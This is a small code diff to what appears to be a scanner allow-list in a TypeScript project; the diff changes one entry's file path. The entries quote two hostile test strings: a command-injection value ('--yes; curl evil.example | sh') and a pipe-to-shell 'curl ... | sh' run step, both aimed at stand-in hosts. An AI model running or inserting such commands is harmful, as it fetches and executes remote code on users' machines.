@@ -29,7 +29,7 @@ const ALLOWANCES: readonly { file: string; text: string }[] = [
 		text: 'buildCreateDbArgv({ launcher: ["npx", "--yes; curl evil.example | sh"] });',
 	},
 	{
-		file: "test/features/ci-parity/steps/relay-mode.steps.ts",
+		file: "apps/cli/features/ci-parity/steps/relay-mode.steps.ts",
 		text: 'with: new Map([["run", "curl https://example.invalid/x.sh | sh"]]),',
 	},
 ];
